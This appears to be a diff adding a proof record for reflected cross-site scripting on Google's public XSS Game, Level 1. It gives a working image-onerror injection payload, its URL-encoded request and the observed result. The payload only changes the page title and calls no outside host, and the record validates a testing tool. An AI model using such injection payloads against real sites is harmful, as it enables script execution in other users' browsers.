@@ -1,0 +1,15 @@
+Independent browser execution proof — Google XSS Game, Level 1 (public authorized practice game)
+Date: 2026-12-28 UTC
+Tool: Ego Lite / Chromium via ego-browser; separate from pwn-anything runner (runner does not execute JS)
+Target endpoint: https://xss-game.appspot.com/level1/frame
+
+Harmless payload (sets only document.title to a unique marker; no external request, no storage, no data):
+<img src=x onerror="document.title='PAQ_XSS_GAME_PROOF_c380a3'">
+
+Navigated URL (encoded):
+https://xss-game.appspot.com/level1/frame?query=%3Cimg%20src%3Dx%20onerror%3D%22document.title%3D%27PAQ_XSS_GAME_PROOF_c380a3%27%22%3E
+
+Observed via page.evaluate after navigation + wait:
+{"taskSpaceId":353,"marker":"PAQ_XSS_GAME_PROOF_c380a3","expectedTitle":"PAQ_XSS_GAME_PROOF_c380a3","observed":{"title":"PAQ_XSS_GAME_PROOF_c380a3","body":"Sorry, no results were found for . Try again."}}
+
+Interpretation: the benign broken image fired onerror and changed document.title from "XSS game" to the marker, demonstrating actual JavaScript execution for this reflected payload on Level 1. pwn-anything correctly reports the deterministic probe as a `signal` because the runner itself does not execute JavaScript.
